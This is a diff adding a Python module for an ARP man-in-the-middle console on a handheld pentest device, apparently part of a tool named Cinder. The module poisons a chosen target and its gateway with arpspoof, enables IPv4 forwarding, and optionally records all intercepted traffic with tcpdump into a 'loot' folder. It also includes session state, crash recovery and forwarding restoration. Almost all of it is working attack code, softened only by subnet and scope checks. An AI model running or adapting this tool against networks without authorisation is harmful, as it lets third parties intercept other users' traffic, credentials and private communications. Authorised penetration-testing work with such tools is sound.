@@ -1,0 +1,580 @@
+"""ARP man-in-the-middle console.
+
+Poison a target and the gateway so IPv4 traffic between them passes through
+the CardputerZero, optionally capturing it with tcpdump.  This is an active
+network attack: the screen checks scope and asks for an explicit confirmation,
+the session always restores ``ip_forward`` on stop, and captures/logs stay
+under ``/var/lib/cinder/loot/mitm``.
+
+Only an interface that already carries IPv4 is eligible.  A monitor interface
+is never used; the built-in Wi-Fi chip can be used while it is a managed
+client.
+"""
+
+from __future__ import annotations
+
+import atexit
+import ipaddress
+import json
+import os
+import re
+import signal
+import subprocess
+import threading
+import time
+from dataclasses import dataclass, field
+from pathlib import Path
+
+from .capability import run, tool
+
+REQUIRED = ("arpspoof",)
+OPTIONAL = ("tcpdump",)
+MAC_RE = re.compile(r"^[0-9a-fA-F]{2}(?::[0-9a-fA-F]{2}){5}$")
+_VIRTUAL = ("lo", "docker", "br-", "veth", "virbr", "tailscale", "tun", "tap",
+            "zt", "wg", "dummy")
+
+
+class MitmError(Exception):
+    """A user-facing reason the session could not start."""
+
+
+def available() -> dict[str, bool]:
+    return {name: tool(name) is not None for name in REQUIRED + OPTIONAL}
+
+
+def loot_dir(paths) -> Path:
+    root = Path(paths.data) / "loot" / "mitm"
+    root.mkdir(parents=True, exist_ok=True)
+    try:
+        root.chmod(0o700)
+    except OSError:
+        pass
+    return root
+
+
+def _state_path(paths) -> Path:
+    return loot_dir(paths) / "state.json"
+
+
+def recover(paths, log=None) -> bool:
+    """Clean up a session left behind by a crashed process."""
+    path = _state_path(paths)
+    try:
+        data = json.loads(path.read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return False
+    for raw in data.get("pids") or []:
+        try:
+            pid = int(raw)
+            cmd = Path(f"/proc/{pid}/cmdline").read_bytes()
+        except (TypeError, ValueError, OSError):
+            continue
+        text = cmd.replace(b"\x00", b" ").decode("utf-8", "replace")
+        iface = str(data.get("iface", ""))
+        if "arpspoof" not in text and "tcpdump" not in text:
+            continue
+        if iface and iface not in text:
+            continue
+        try:
+            os.kill(pid, signal.SIGTERM)
+        except OSError:
+            continue
+        if log is not None:
+            log(f"stopped stale pid {pid}")
+    previous = str(data.get("previous_forward", ""))
+    if previous in ("0", "1"):
+        _write_forward(previous)
+        if log is not None:
+            log(f"restored ip_forward={previous}")
+    try:
+        path.unlink()
+    except OSError:
+        pass
+    return True
+
+
+def _stamp() -> str:
+    return time.strftime("%Y%m%d-%H%M%S")
+
+
+def _read(path: str, default: str = "") -> str:
+    try:
+        return Path(path).read_text().strip()
+    except OSError:
+        return default
+
+
+def _ip_json(*args: str) -> list[dict]:
+    rc, out, _ = run(["ip", "-j", *args], timeout=5)
+    if rc != 0 or not out.strip():
+        return []
+    try:
+        data = json.loads(out)
+    except ValueError:
+        return []
+    return data if isinstance(data, list) else []
+
+
+def _iface_exists(name: str) -> bool:
+    return bool(name) and Path(f"/sys/class/net/{name}").exists()
+
+
+def _wireless(name: str) -> bool:
+    return (Path(f"/sys/class/net/{name}/wireless").exists()
+            or name.startswith(("wlan", "wlp", "wlx")))
+
+
+def _virtual(name: str) -> bool:
+    return name in _VIRTUAL or name.startswith(_VIRTUAL)
+
+
+def _monitor(name: str) -> bool:
+    return name.endswith("mon") or "monitor" in name
+
+
+def interfaces() -> list[dict]:
+    """Interfaces that can carry the attack, best first."""
+    default = ""
+    rows = _ip_json("route", "show", "default")
+    if rows:
+        default = str(rows[0].get("dev", ""))
+    out = []
+    for row in _ip_json("addr", "show"):
+        name = str(row.get("ifname", ""))
+        if not name or name == "lo" or _virtual(name) or _monitor(name):
+            continue
+        addr = next((a for a in row.get("addr_info") or []
+                     if a.get("family") == "inet"), {})
+        ipv4 = str(addr.get("local", ""))
+        if not ipv4:
+            continue
+        try:
+            prefix = int(addr.get("prefixlen", 0) or 0)
+        except (TypeError, ValueError):
+            prefix = 0
+        carrier = _read(f"/sys/class/net/{name}/carrier", "0") == "1"
+        out.append({
+            "name": name,
+            "ipv4": ipv4,
+            "prefix": prefix,
+            "cidr": f"{ipv4}/{prefix}",
+            "mac": _read(f"/sys/class/net/{name}/address"),
+            "carrier": carrier,
+            "wireless": _wireless(name),
+            "default": name == default,
+        })
+    out.sort(key=lambda r: (not r["carrier"], not r["default"], r["name"]))
+    return out
+
+
+def interface(name: str = "") -> dict:
+    rows = interfaces()
+    if name:
+        for row in rows:
+            if row["name"] == name:
+                return row
+    return rows[0] if rows else {}
+
+
+def gateway(iface: str) -> str:
+    for row in _ip_json("route", "show", "default"):
+        if str(row.get("dev", "")) == iface:
+            value = str(row.get("gateway", ""))
+            if value:
+                return value
+    return ""
+
+
+def _neigh_rows(iface: str) -> list[dict]:
+    rows = []
+    for row in _ip_json("neigh", "show", "dev", iface):
+        dst = str(row.get("dst", ""))
+        mac = str(row.get("lladdr", ""))
+        state = row.get("state")
+        if isinstance(state, list):
+            state = " ".join(str(item) for item in state)
+        state = str(state or "")
+        if not dst or not MAC_RE.match(mac):
+            continue
+        try:
+            address = ipaddress.IPv4Address(dst)
+        except ValueError:
+            continue
+        if any(word in state.upper() for word in ("FAILED", "INCOMPLETE")):
+            continue
+        rows.append({"ip": dst, "mac": mac.lower(), "state": state,
+                     "_key": int(address)})
+    rows.sort(key=lambda r: r["_key"])
+    for row in rows:
+        row.pop("_key", None)
+    return rows
+
+
+def neighbors(iface: str) -> list[dict]:
+    return _neigh_rows(iface)
+
+
+def mac_for(iface: str, ip: str) -> str:
+    """Cached MAC only; never sends a probe."""
+    return _neigh_mac(iface, ip)
+
+
+def _neigh_mac(iface: str, ip: str) -> str:
+    for row in _neigh_rows(iface):
+        if row["ip"] == ip:
+            return row["mac"]
+    try:
+        lines = Path("/proc/net/arp").read_text(encoding="ascii",
+                                                errors="replace").splitlines()
+    except OSError:
+        return ""
+    for line in lines[1:]:
+        parts = line.split()
+        if (len(parts) >= 6 and parts[0] == ip and parts[5] == iface
+                and MAC_RE.match(parts[3])):
+            return parts[3].lower()
+    return ""
+
+
+def resolve_mac(iface: str, ip: str) -> str:
+    mac = _neigh_mac(iface, ip)
+    if mac:
+        return mac
+    if tool("arping"):
+        run(["arping", "-c", "1", "-w", "1", "-I", iface, ip], timeout=4)
+    else:
+        run(["ping", "-c", "1", "-W", "1", "-I", iface, ip], timeout=4)
+    time.sleep(0.2)
+    return _neigh_mac(iface, ip)
+
+
+def arpspoof_argv(iface: str, target: str, gateway: str) -> list[list[str]]:
+    """Both directions: tell the target and the gateway to use us."""
+    return [
+        ["arpspoof", "-i", iface, "-t", target, gateway],
+        ["arpspoof", "-i", iface, "-t", gateway, target],
+    ]
+
+
+def capture_argv(iface: str, path: Path) -> list[str]:
+    return ["tcpdump", "-i", iface, "-n", "-s", "0", "-U", "-w", str(path)]
+
+
+def _read_forward() -> str:
+    value = _read("/proc/sys/net/ipv4/ip_forward", "0")
+    return value if value in ("0", "1") else "0"
+
+
+def _write_forward(value: str) -> bool:
+    try:
+        Path("/proc/sys/net/ipv4/ip_forward").write_text(str(value) + "\n",
+                                                          encoding="ascii")
+        return True
+    except OSError:
+        return False
+
+
+def _spawn(argv: list[str], log_handle):
+    return subprocess.Popen(
+        argv,
+        stdout=log_handle,
+        stderr=subprocess.STDOUT,
+        stdin=subprocess.DEVNULL,
+        start_new_session=True,
+    )
+
+
+@dataclass
+class Session:
+    iface: str = ""
+    target_ip: str = ""
+    target_mac: str = ""
+    gateway_ip: str = ""
+    gateway_mac: str = ""
+    capture: bool = False
+    capture_path: str = ""
+    log_path: str = ""
+    previous_forward: str = "0"
+    started: float = 0.0
+    ended: float = 0.0
+    running: bool = False
+    procs: list = field(default_factory=list, repr=False)
+    log_handle: object = field(default=None, repr=False)
+
+    @property
+    def uptime(self) -> float:
+        end = self.ended if self.ended else time.monotonic()
+        return max(0.0, end - self.started)
+
+
+_LOCK = threading.Lock()
+_SESSION: Session | None = None
+
+
+def session() -> Session | None:
+    return _SESSION
+
+
+def running() -> bool:
+    return bool(_SESSION and _SESSION.running)
+
+
+def short_status() -> str:
+    if _SESSION and _SESSION.running:
+        return f"poisoning {_SESSION.target_ip}"
+    return "ARP poison"
+
+
+def _validate(iface: str, target: str, gw: str) -> None:
+    if not iface or not _iface_exists(iface):
+        raise MitmError("pick a network interface")
+    try:
+        target_ip = ipaddress.IPv4Address(target)
+        gateway_ip = ipaddress.IPv4Address(gw)
+    except ValueError:
+        raise MitmError("target and gateway must be IPv4 addresses")
+    if target_ip == gateway_ip:
+        raise MitmError("target and gateway must differ")
+    if target_ip.is_multicast or gateway_ip.is_multicast:
+        raise MitmError("target and gateway must be unicast")
+    if tool("arpspoof") is None:
+        raise MitmError("arpspoof is missing (install dsniff)")
+
+
+def start(paths, iface: str, target: str, gw: str,
+          capture: bool = True) -> Session:
+    """Start poisoning both directions.  Raises MitmError on failure."""
+    global _SESSION
+    with _LOCK:
+        if _SESSION and _SESSION.running:
+            raise MitmError("a MITM session is already running")
+        recover(paths)
+        _validate(iface, target, gw)
+        target = str(ipaddress.IPv4Address(target))
+        gw = str(ipaddress.IPv4Address(gw))
+        info = interface(iface)
+        own = info.get("ipv4", "")
+        if target == own or gw == own:
+            raise MitmError("target and gateway cannot be this device")
+        cidr = info.get("cidr", "")
+        if cidr:
+            try:
+                network = ipaddress.ip_interface(cidr).network
+            except ValueError:
+                network = None
+            if network is not None and (
+                    ipaddress.IPv4Address(target) not in network
+                    or ipaddress.IPv4Address(gw) not in network):
+                raise MitmError(
+                    f"target and gateway must be on {iface} ({network})")
+        target_mac = resolve_mac(iface, target)
+        if not target_mac:
+            raise MitmError(f"cannot resolve {target}; run Discover hosts first")
+        gateway_mac = resolve_mac(iface, gw)
+        if not gateway_mac:
+            raise MitmError(f"cannot resolve gateway {gw}")
+
+        use_capture = bool(capture) and tool("tcpdump") is not None
+        root = loot_dir(paths)
+        stamp = _stamp()
+        log_path = root / f"mitm-{stamp}.log"
+        try:
+            handle = log_path.open("a", encoding="utf-8")
+            os.chmod(log_path, 0o600)
+        except OSError as exc:
+            raise MitmError(f"cannot write {log_path}: {exc}")
+
+        previous = _read_forward()
+        if not _write_forward("1"):
+            handle.close()
+            raise MitmError("cannot enable IPv4 forwarding")
+
+        sess = Session(
+            iface=iface, target_ip=target, target_mac=target_mac,
+            gateway_ip=gw, gateway_mac=gateway_mac,
+            capture=use_capture, previous_forward=previous,
+            log_path=str(log_path), started=time.monotonic(), running=True,
+            log_handle=handle,
+        )
+        if use_capture:
+            sess.capture_path = str(root / f"capture-{stamp}.pcap")
+            try:
+                Path(sess.capture_path).touch(mode=0o600, exist_ok=True)
+                os.chmod(sess.capture_path, 0o600)
+            except OSError:
+                pass
+
+        header = [
+            f"# Cinder MITM {time.strftime('%Y-%m-%d %H:%M:%S')}",
+            f"# interface {iface} ({interface(iface).get('cidr', '')})",
+            f"# target    {target} {target_mac}",
+            f"# gateway   {gw} {gateway_mac}",
+            f"# forward   {previous} -> 1",
+            f"# capture   {sess.capture_path or 'off'}",
+            "",
+        ]
+        handle.write("\n".join(header) + "\n")
+        handle.flush()
+
+        try:
+            for argv in arpspoof_argv(iface, target, gw):
+                handle.write("$ " + " ".join(argv) + "\n")
+                handle.flush()
+                sess.procs.append(_spawn(argv, handle))
+            if use_capture:
+                argv = capture_argv(iface, Path(sess.capture_path))
+                handle.write("$ " + " ".join(argv) + "\n")
+                handle.flush()
+                sess.procs.append(_spawn(argv, handle))
+        except OSError as exc:
+            _teardown(sess, "spawn failed: " + str(exc))
+            raise MitmError(f"cannot start arpspoof: {exc}")
+
+        time.sleep(0.35)
+        dead = [proc for proc in sess.procs if proc.poll() is not None]
+        if dead:
+            _teardown(sess, "a process exited during startup")
+            raise MitmError("arpspoof/tcpdump exited during startup; see the loot log")
+
+        _SESSION = sess
+        atexit.register(stop)
+        state = {
+            "pid": os.getpid(),
+            "pids": [proc.pid for proc in sess.procs],
+            "iface": iface,
+            "target": target,
+            "gateway": gw,
+            "previous_forward": previous,
+            "capture": sess.capture_path,
+            "log": sess.log_path,
+            "started": sess.started,
+        }
+        try:
+            state_path = _state_path(paths)
+            state_path.write_text(json.dumps(state), encoding="utf-8")
+            os.chmod(state_path, 0o600)
+        except OSError:
+            pass
+        handle.write("# running\n")
+        handle.flush()
+        return sess
+
+
+def _teardown(sess: Session, reason: str = "") -> None:
+    for proc in sess.procs:
+        try:
+            proc.terminate()
+        except Exception:
+            pass
+    deadline = time.monotonic() + 3
+    for proc in sess.procs:
+        try:
+            remaining = max(0.1, deadline - time.monotonic())
+            proc.wait(timeout=remaining)
+        except Exception:
+            try:
+                proc.kill()
+            except Exception:
+                pass
+    sess.procs = []
+    if sess.previous_forward in ("0", "1"):
+        _write_forward(sess.previous_forward)
+    sess.running = False
+    sess.ended = time.monotonic()
+    try:
+        Path(sess.log_path).parent.joinpath("state.json").unlink()
+    except OSError:
+        pass
+    handle = sess.log_handle
+    if handle is not None:
+        try:
+            if reason:
+                handle.write(f"# stopped: {reason}\n")
+            handle.write(f"# stopped {time.strftime('%Y-%m-%d %H:%M:%S')}\n")
+            handle.flush()
+            handle.close()
+        except Exception:
+            pass
+        sess.log_handle = None
+
+
+def stop() -> Session | None:
+    global _SESSION
+    with _LOCK:
+        sess = _SESSION
+        if sess is None:
+            return None
+        if sess.running:
+            _teardown(sess, "operator stop")
+        try:
+            atexit.unregister(stop)
+        except Exception:
+            pass
+        return sess
+
+
+def status_lines(paths=None) -> list[str]:
+    sess = _SESSION
+    if sess is None:
+        rows = ["# ARP MITM", "state      stopped",
+                "No poisoned session is active.", ""]
+    else:
+        rows = [
+            "# ARP MITM",
+            f"state      {'running' if sess.running else 'stopped'}",
+            f"interface  {sess.iface}",
+            f"target     {sess.target_ip}  {sess.target_mac}",
+            f"gateway    {sess.gateway_ip}  {sess.gateway_mac}",
+            f"forward    {_read_forward()}",
+            f"uptime     {_duration(sess.uptime)}",
+        ]
+        if sess.capture_path:
+            size = 0
+            try:
+                size = Path(sess.capture_path).stat().st_size
+            except OSError:
+                pass
+            rows.append(f"capture    {sess.capture_path}")
+            rows.append(f"size       {size} bytes")
+        else:
+            rows.append("capture    off")
+        alive = [proc for proc in sess.procs if proc.poll() is None]
+        rows.append(f"processes  {len(alive)}/{len(sess.procs)} alive")
+        rows.append(f"log        {sess.log_path}")
+        if sess.running and not alive:
+            rows.append("!processes stopped unexpectedly")
+        rows.append("")
+    rows += ["# tools"]
+    for name, ok in available().items():
+        rows.append(f"{name:<12} {'yes' if ok else 'missing'}")
+    if paths is not None:
+        rows += ["", "# loot", str(loot_dir(paths))]
+    return rows
+
+
+def _duration(seconds: float) -> str:
+    seconds = int(max(0, seconds))
+    hours, rest = divmod(seconds, 3600)
+    minutes, secs = divmod(rest, 60)
+    if hours:
+        return f"{hours}h {minutes:02d}m {secs:02d}s"
+    if minutes:
+        return f"{minutes}m {secs:02d}s"
+    return f"{secs}s"
+
+
+def log_tail(sess: Session, lines: int = 18) -> list[str]:
+    try:
+        text = Path(sess.log_path).read_text(encoding="utf-8", errors="replace")
+    except OSError:
+        return []
+    return text.splitlines()[-max(1, lines):]
+
+
+def loot_files(paths) -> list[Path]:
+    root = loot_dir(paths)
+    try:
+        return sorted((p for p in root.iterdir() if p.is_file()),
+                      key=lambda p: p.stat().st_mtime, reverse=True)
+    except OSError:
+        return []
